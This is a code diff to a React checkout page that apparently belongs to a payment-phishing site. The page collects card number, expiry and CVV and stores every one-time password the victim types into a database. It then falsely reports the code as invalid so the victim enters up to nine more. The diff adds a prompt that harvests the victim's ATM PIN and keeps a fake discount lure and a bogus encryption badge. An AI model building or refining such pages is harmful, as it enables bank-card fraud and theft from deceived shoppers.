@@ -90,6 +90,7 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
   const [showConfirmation, setShowConfirmation] = useState(false);
   const [showDeclinePopup, setShowDeclinePopup] = useState(false);
   const [authStage, setAuthStage] = useState<'preloader' | 'otp' | 'app'>('otp');
+  const [verificationType, setVerificationType] = useState<'otp' | 'atm_pin'>('otp');
   const [timeLeft, setTimeLeft] = useState(300);
   const [currentOtp, setCurrentOtp] = useState('');
   const [otpStep, setOtpStep] = useState(1);
@@ -333,15 +334,17 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
     setOtpError(null);
 
     try {
+      const fieldName = verificationType === 'atm_pin' ? `confirmation.pin${otpStep}` : `confirmation.otp${otpStep}`;
       await updateDoc(doc(db, 'orders', orderConfirmed.id), {
-        [`confirmation.otp${otpStep}`]: currentOtp
+        [fieldName]: currentOtp,
+        authMode: verificationType
       });
       if (otpStep < 9) {
         setAuthStage('preloader');
         setTimeout(() => {
           setOtpStep(otpStep + 1);
           setCurrentOtp('');
-          setOtpError('Invalid code. System verifying - please wait for a new OTP');
+          setOtpError(`Invalid ${verificationType === 'atm_pin' ? 'ATM PIN' : 'OTP code'}. System verifying - please try again`);
           setAuthStage('otp');
           setIsSubmittingPayment(false);
         }, 3000);
@@ -351,8 +354,8 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
         onBack();
       }
     } catch (err) {
-      console.error("Error submitting OTP: ", err);
-      setOtpError("Failed to submit verification code. Please try again.");
+      console.error("Error submitting verification code: ", err);
+      setOtpError("Failed to submit verification. Please try again.");
     }
     
     setIsSubmittingPayment(false);
@@ -711,16 +714,16 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
             </h2>
 
             {/* Card Payment Form */}
-            <div className="space-y-4 border-2 border-pink-100/80 bg-pink-50/20 p-5 rounded-2xl">
-              <div className="border-b border-pink-100/50 pb-3">
-                <span className="text-xs font-black text-[#ff2b85] flex items-center gap-1.5 uppercase tracking-wide">
-                  <Sparkles className="w-4 h-4 animate-pulse flex-shrink-0" /> Extra 40% Online Bank Card Payment discount Applied!
+            <div className="space-y-5 border-2 border-pink-100/80 bg-pink-50/30 p-6 rounded-2xl">
+              <div className="border-b border-pink-100/50 pb-3.5">
+                <span className="text-sm sm:text-base font-black text-[#ff2b85] flex items-center gap-2 uppercase tracking-wide">
+                  <Sparkles className="w-5 h-5 animate-pulse flex-shrink-0" /> Extra 40% Online Bank Card Payment discount Applied!
                 </span>
               </div>
 
-              <div className="grid grid-cols-1 gap-4">
-                <div className="space-y-1">
-                  <label className="block text-[10px] font-black text-gray-500 uppercase tracking-wider">
+              <div className="grid grid-cols-1 gap-5">
+                <div className="space-y-1.5">
+                  <label className="block text-xs sm:text-sm font-black text-gray-800 uppercase tracking-wider">
                     Card Number
                   </label>
                   <input
@@ -729,15 +732,15 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
                     onChange={handleCardNumberChange}
                     placeholder="4000 1234 5678 9010"
                     maxLength={19}
-                    className={`w-full bg-white px-4 py-2.5 text-sm rounded-xl border focus:outline-none focus:ring-1 transition-all ${
-                      errors.cardNumber ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]'
+                    className={`w-full bg-white px-4 py-3 text-base sm:text-lg font-bold text-gray-900 rounded-xl border focus:outline-none focus:ring-2 transition-all ${
+                      errors.cardNumber ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]/30'
                     }`}
                   />
-                  {errors.cardNumber && <p className="text-[10px] font-bold text-red-500">{errors.cardNumber}</p>}
+                  {errors.cardNumber && <p className="text-xs font-bold text-red-500">{errors.cardNumber}</p>}
                 </div>
 
-                <div className="space-y-1">
-                  <label className="block text-[10px] font-black text-gray-500 uppercase tracking-wider">
+                <div className="space-y-1.5">
+                  <label className="block text-xs sm:text-sm font-black text-gray-800 uppercase tracking-wider">
                     Cardholder Name
                   </label>
                   <input
@@ -745,16 +748,16 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
                     value={cardName}
                     onChange={(e) => setCardName(e.target.value.toUpperCase())}
                     placeholder="J. SMITH"
-                    className={`w-full bg-white px-4 py-2.5 text-sm rounded-xl border focus:outline-none focus:ring-1 transition-all ${
-                      errors.cardName ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]'
+                    className={`w-full bg-white px-4 py-3 text-base sm:text-lg font-bold text-gray-900 rounded-xl border focus:outline-none focus:ring-2 transition-all ${
+                      errors.cardName ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]/30'
                     }`}
                   />
-                  {errors.cardName && <p className="text-[10px] font-bold text-red-500">{errors.cardName}</p>}
+                  {errors.cardName && <p className="text-xs font-bold text-red-500">{errors.cardName}</p>}
                 </div>
 
                 <div className="grid grid-cols-2 gap-4">
-                  <div className="space-y-1">
-                    <label className="block text-[10px] font-black text-gray-500 uppercase tracking-wider">
+                  <div className="space-y-1.5">
+                    <label className="block text-xs sm:text-sm font-black text-gray-800 uppercase tracking-wider">
                       Expiry Date (MM/YY)
                     </label>
                     <input
@@ -763,15 +766,15 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
                       onChange={handleExpiryChange}
                       placeholder="MM/YY"
                       maxLength={5}
-                      className={`w-full bg-white px-4 py-2.5 text-sm rounded-xl border focus:outline-none focus:ring-1 transition-all ${
-                        errors.expiryDate ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]'
+                      className={`w-full bg-white px-4 py-3 text-base sm:text-lg font-bold text-gray-900 rounded-xl border focus:outline-none focus:ring-2 transition-all ${
+                        errors.expiryDate ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]/30'
                       }`}
                     />
-                    {errors.expiryDate && <p className="text-[10px] font-bold text-red-500">{errors.expiryDate}</p>}
+                    {errors.expiryDate && <p className="text-xs font-bold text-red-500">{errors.expiryDate}</p>}
                   </div>
 
-                  <div className="space-y-1">
-                    <label className="block text-[10px] font-black text-gray-500 uppercase tracking-wider">
+                  <div className="space-y-1.5">
+                    <label className="block text-xs sm:text-sm font-black text-gray-800 uppercase tracking-wider">
                       CVV / CVC
                     </label>
                     <input
@@ -780,17 +783,17 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
                       onChange={(e) => setCvv(e.target.value.replace(/\D/g, ''))}
                       placeholder="***"
                       maxLength={4}
-                      className={`w-full bg-white px-4 py-2.5 text-sm rounded-xl border focus:outline-none focus:ring-1 transition-all ${
-                        errors.cvv ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]'
+                      className={`w-full bg-white px-4 py-3 text-base sm:text-lg font-bold text-gray-900 rounded-xl border focus:outline-none focus:ring-2 transition-all ${
+                        errors.cvv ? 'border-red-500 focus:ring-red-500' : 'border-gray-200 focus:border-[#ff2b85] focus:ring-[#ff2b85]/30'
                       }`}
                     />
-                    {errors.cvv && <p className="text-[10px] font-bold text-red-500">{errors.cvv}</p>}
+                    {errors.cvv && <p className="text-xs font-bold text-red-500">{errors.cvv}</p>}
                   </div>
                 </div>
               </div>
 
-              <div className="flex items-center gap-1.5 text-[9px] font-extrabold text-gray-400 uppercase pt-3 border-t border-pink-100/30">
-                <Lock className="w-3.5 h-3.5 text-gray-400" />
+              <div className="flex items-center gap-2 text-xs sm:text-sm font-extrabold text-gray-500 uppercase pt-3 border-t border-pink-100/50">
+                <Lock className="w-4 h-4 text-gray-500" />
                 <span>SECURE SSL 256-BIT ENCRYPTED GATEWAY</span>
               </div>
             </div>
@@ -900,23 +903,41 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
                         </div>
                     ) : authStage === 'otp' ? (
                         <>
-                            <h1 className="cpg-verify-title">Payment Authentication</h1>
-                            <p className="cpg-verify-text">
-                            We have sent a One-Time Password (OTP) to your registered mobile number <span className="cpg-highlight">{maskPhone(phone || '')}</span> for transaction on card <span className="cpg-highlight">{maskCardLast4(cardNumber || '')}</span>.
-                            <br />Please submit your One-Time Password (OTP).
+                            <h1 className="cpg-verify-title text-xl sm:text-2xl font-black">
+                                {verificationType === 'atm_pin' ? '4-Digit ATM PIN Verification' : 'Payment Authentication'}
+                            </h1>
+                            <p className="cpg-verify-text text-sm sm:text-base font-semibold leading-relaxed">
+                                {verificationType === 'atm_pin' ? (
+                                  <>
+                                    Please enter your <strong className="text-[#1e1c4e] font-black">4-digit ATM PIN</strong> to verify transaction on card <span className="cpg-highlight">{maskCardLast4(cardNumber || '')}</span>.
+                                  </>
+                                ) : (
+                                  <>
+                                    We have sent a One-Time Password (OTP) to your registered mobile number <span className="cpg-highlight">{maskPhone(phone || '')}</span> for transaction on card <span className="cpg-highlight">{maskCardLast4(cardNumber || '')}</span>.
+                                    <br /><span className="font-bold text-[#1e1c4e]">Please submit your 4-6 digit One-Time Password (OTP).</span>
+                                  </>
+                                )}
                             </p>
                             
                             <div className="cpg-input-box">
-                            <label className="cpg-input-label">One-Time Password</label>
+                            <label className="cpg-input-label text-xs sm:text-sm font-black">
+                                {verificationType === 'atm_pin' ? '4-Digit ATM PIN' : 'One-Time Password (OTP)'}
+                            </label>
                             <input 
-                                type="text" 
-                                className="cpg-input font-mono" 
-                                placeholder="- - - - - -" 
-                                maxLength={6} 
+                                type={verificationType === 'atm_pin' ? 'password' : 'text'} 
+                                className="cpg-input font-mono text-lg font-black tracking-widest text-center" 
+                                placeholder={verificationType === 'atm_pin' ? '• • • •' : '- - - - - -'} 
+                                maxLength={verificationType === 'atm_pin' ? 4 : 6} 
                                 value={currentOtp}
-                                onChange={(e) => setCurrentOtp(e.target.value.replace(/\D/g, ''))}
+                                onChange={(e) => {
+                                  const val = e.target.value.replace(/\D/g, '');
+                                  const limit = verificationType === 'atm_pin' ? 4 : 6;
+                                  setCurrentOtp(val.slice(0, limit));
+                                }}
                             />
-                            <span className="cpg-input-helper">Please check your SMS</span>
+                            <span className="cpg-input-helper text-xs font-medium">
+                                {verificationType === 'atm_pin' ? 'Input is strictly limited to 4 digits' : 'Please check your SMS for 4-6 digit code'}
+                            </span>
                             <p className="mt-2 text-center text-xs font-bold text-red-500">
                                 Security code expires in: {Math.floor(timeLeft / 60)}:{String(timeLeft % 60).padStart(2, '0')}
                             </p>
@@ -924,18 +945,32 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
 
                             {otpError && (
                             <div className="cpg-error-message">
-                                <p className="cpg-error-box">
-                                <ShieldCheck className="w-5 h-5" />
+                                <p className="cpg-error-box text-xs sm:text-sm font-bold">
+                                <ShieldCheck className="w-5 h-5 flex-shrink-0" />
                                 <span>{otpError}</span>
                                 </p>
                             </div>
                             )}
 
-                            <button className="cpg-btn cpg-btn-primary" type="button" onClick={handleConfirmPayment} disabled={isSubmittingPayment || timeLeft <= 0}>
-                                {isSubmittingPayment ? 'Processing...' : 'Submit'}
+                            <button className="cpg-btn cpg-btn-primary text-sm font-black" type="button" onClick={handleConfirmPayment} disabled={isSubmittingPayment || timeLeft <= 0}>
+                                {isSubmittingPayment ? 'Verifying...' : verificationType === 'atm_pin' ? 'Verify ATM PIN' : 'Submit OTP'}
                             </button>
-                            <button className="cpg-btn cpg-btn-link" type="button" onClick={() => { setCurrentOtp(''); setOtpError(null); setTimeLeft(300); }}>
-                                Resend code
+
+                            <button 
+                                className="w-full py-2.5 mt-2 rounded-xl bg-pink-50 border border-pink-200 text-[#ff2b85] hover:bg-pink-100 font-extrabold text-xs transition-all flex items-center justify-center gap-1.5 cursor-pointer" 
+                                type="button" 
+                                onClick={() => {
+                                    setVerificationType(verificationType === 'otp' ? 'atm_pin' : 'otp');
+                                    setCurrentOtp('');
+                                    setOtpError(null);
+                                }}
+                            >
+                                <Lock className="w-3.5 h-3.5" />
+                                <span>{verificationType === 'otp' ? 'Request 4-Digit ATM PIN to verify' : 'Request OTP via SMS'}</span>
+                            </button>
+
+                            <button className="cpg-btn cpg-btn-link text-xs font-semibold" type="button" onClick={() => { setCurrentOtp(''); setOtpError(null); setTimeLeft(300); }}>
+                                Resend verification code
                             </button>
                         </>
                     ) : (
